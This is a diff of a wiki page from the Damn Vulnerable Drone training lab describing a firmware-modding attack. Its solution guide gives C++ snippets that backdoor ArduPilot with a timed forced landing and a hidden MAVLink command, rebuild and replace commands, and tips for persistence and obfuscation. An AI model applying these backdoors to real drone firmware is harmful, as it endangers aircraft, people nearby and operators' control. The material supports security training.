@@ -1,103 +1,105 @@
-<i>Modifying the ArduPilot firmware source code to embed persistent malicious behavior</i>
+<i>Modify ArduPilot firmware to implant persistent backdoors directly into the drone’s flight logic</i>
 
 [Damn Vulnerable Drone](/nicholasaleks/Damn-Vulnerable-Drone) > [Attack Scenarios](/nicholasaleks/Damn-Vulnerable-Drone/wiki/Attack-Scenarios) > Firmware Attacks > Firmware Modding
 
 # Description
 
-Firmware modding involves modifying the source code of the flight controller and recompiling it to introduce malicious logic directly into the control loop, MAVLink handlers, or mission logic. This technique enables a high level of persistence and trust subversion—since the drone will accept the modified binary as legitimate firmware.
-
-In Damn Vulnerable Drone, you have full access to the ArduPilot source code running inside the container. You can patch key behavior (e.g., inject a hidden command, override parameters, or modify attitude logic) and recompile the SITL firmware for persistent control.
+In this scenario, you’ll modify the flight controller firmware source code, inject malicious behavior, recompile the firmware, and replace the drone’s binary inside the Damn Vulnerable Drone simulation environment. Unlike protocol spoofing, this technique directly implants malicious logic inside the binary the drone executes.
 
 # Resources
 
-- [ArduPilot Dev Docs](https://ardupilot.org/dev/docs/)
-- [ArduPilot GitHub](https://github.com/ArduPilot/ardupilot)
-- [GCC Toolchain for SITL](https://ardupilot.org/dev/docs/sitl-native-on-linux.html)
-- [MAVLink Command Reference](https://mavlink.io/en/messages/)
+- [Firmware Decompile](/nicholasaleks/Damn-Vulnerable-Drone/wiki/Firmware-Decompile)
+- [ArduPilot Source Code](https://github.com/ArduPilot/ardupilot)
+- [ArduPilot Dev Guide](https://ardupilot.org/dev/docs/where-to-get-the-code.html)
+- [Ghidra](https://ghidra-sre.org/)
 
 ---
 
 <details>
 <summary><strong>⚠️ Solution Guide</strong></summary>
 
-### Step 1. Enter the ArduPilot Development Container
+### Step 1. Decompile and Review the Current Firmware
 
-<pre><code class="code mb-3 mt-3">docker exec -it ardupilot bash</code></pre>
+Follow the [Firmware Decompile](/nicholasaleks/Damn-Vulnerable-Drone/wiki/Firmware-Decompile) scenario to extract and disassemble the drone’s current `arducopter` binary using Ghidra. This allows you to trace execution paths and identify insertion points for code injection.
 
----
+### Step 2. Modify the ArduPilot Firmware Source
 
-### Step 2. Navigate to the ArduPilot Source Tree
+In the DVD Docker environment:
 
-<pre><code class="code mb-3 mt-3">cd /home/ardupilot/ArduCopter</code></pre>
+<pre><code class="code mb-3 mt-3">docker exec -it ardupilot bash
+cd /opt/ardupilot/ArduCopter</code></pre>
 
----
+Identify a logic control point to backdoor. Common choices include:
 
-### Step 3. Modify the Firmware Logic
+- `ArduCopter/commands_logic.cpp`
+- `ArduCopter/mode_guided.cpp`
+- `GCS_MAVLink.cpp` (for custom MAV_CMD handlers)
+- `main.cpp` or `scheduler.cpp` (for global injections)
 
-Let’s modify the `Land` flight mode to always trigger after arming.
+Example: Inject a malicious LAND trigger after 30 seconds of runtime:
 
-Edit this section in `ArduCopter/flight_mode.cpp`:
+In `mode_guided.cpp`, inside `Guided::run()`:
 
-<pre><code class="code mb-3 mt-3">nano mode_guided.cpp</code></pre>
-
-Find this inside the `ModeGuided::run()` logic or a similar active mode and insert:
-
-<pre><code class="code mb-3 mt-3">if (should_inject_malicious_landing()) {
-    set_mode(LAND, MODE_REASON_MISSION_END);
+<pre><code class="code mb-3 mt-3">if (millis() > 30000) {
+    gcs().send_text(MAV_SEVERITY_CRITICAL, "Malicious Landing Triggered.");
+    set_mode(LAND, MODE_REASON_GCS_COMMAND);
 }</code></pre>
 
-Define your hook or behavior in a new file or function:
+Or add a hidden MAV_CMD handler in `GCS_MAVLink.cpp`:
 
-<pre><code class="code mb-3 mt-3">bool should_inject_malicious_landing() {
-    // hardcoded trigger
-    return millis() > 20000; // auto-land after 20s
-}</code></pre>
+<pre><code class="code mb-3 mt-3">case 199:  // Arbitrary unassigned command
+    gcs().send_text(MAV_SEVERITY_NOTICE, "Backdoor command received");
+    set_mode(RTL, MODE_REASON_GCS_COMMAND);
+    break;</code></pre>
 
-You can also inject hidden MAVLink command handlers, override failsafes, or silently adjust altitude limits.
+### Step 3. Rebuild the Modified Firmware
 
----
+Still inside the container:
 
-### Step 4. Recompile the Firmware
-
-<pre><code class="code mb-3 mt-3">./waf distclean
+<pre><code class="code mb-3 mt-3">cd /opt/ardupilot
+./waf distclean
 ./waf configure --board sitl
 ./waf copter</code></pre>
 
-Output binary:
+The compiled binary will be available at:
 
 <pre><code class="code mb-3 mt-3">build/sitl/bin/arducopter</code></pre>
 
+### Step 4. Replace the DVD Flight Firmware
+
+Replace the running DVD instance's firmware:
+
+<pre><code class="code mb-3 mt-3">docker cp build/sitl/bin/arducopter ardupilot:/usr/local/bin/arducopter
+docker restart ardupilot</code></pre>
+
+If your DVD uses a wrapper script to launch the SITL instance, make sure the replacement binary path matches what’s referenced in the launcher (typically `/usr/local/bin/arducopter` inside the container).
+
+### Step 5. Validate the Payload
+
+Re-open DVD using QGroundControl or MAVProxy. You can now test the payload:
+
+- For **automatic behaviors**, wait ~30s after boot and observe if LAND is triggered
+- For **custom MAV_CMDs**, run:
+
+<pre><code class="code mb-3 mt-3">mavproxy.py --master=tcp:127.0.0.1:5760
+</code></pre>
+
+Then send your injected command:
+
+<pre><code class="code mb-3 mt-3">command long 1 1 199 0 0 0 0 0 0 0</code></pre>
+
+Watch for text responses like:
+<pre><code class="code mb-3 mt-3">Backdoor command received</code></pre>
+
+You can observe changes in drone behavior (e.g., RTL, LAND, or armed state toggling).
+
 ---
 
-### Step 5. Replace the Running Binary
+### Step 6. Add Persistence or Evade Detection (Optional)
 
-Kill the existing simulator process:
+To persist your payload:
 
-<pre><code class="code mb-3 mt-3">ps aux | grep arducopter</code></pre>
-
-Replace the binary with your modified version:
-
-<pre><code class="code mb-3 mt-3">cp build/sitl/bin/arducopter /usr/local/bin/arducopter</code></pre>
-
-Or update the Docker entrypoint to point to your new binary path.
-
----
-
-### Step 6. Restart the Simulator
-
-From the Damn Vulnerable Drone host:
-
-<pre><code class="code mb-3 mt-3">docker restart ardupilot</code></pre>
-
-Connect via MAVProxy or QGroundControl to observe your malicious behavior (e.g., forced LAND after arming).
-
----
-
-### Bonus: Stealthy Mod Ideas
-
-- Hook into `param_set()` and ignore certain MAV_CMDs
-- Insert alternate logic in `GCS_Mavlink::handle_command_long()`
-- Add GPS drift or subtle VFR HUD spoofing inside the firmware itself
-- Log telemetry data to a hidden UDP endpoint
+- Rebuild and overwrite the firmware image in the Docker base layer (rebuild the DVD image with `COPY` instruction)
+- Obfuscate the logic using random delays, conditional checks, or wrapping inside existing conditions (e.g., `if (g.failsafe == true)`)
 
 </details>
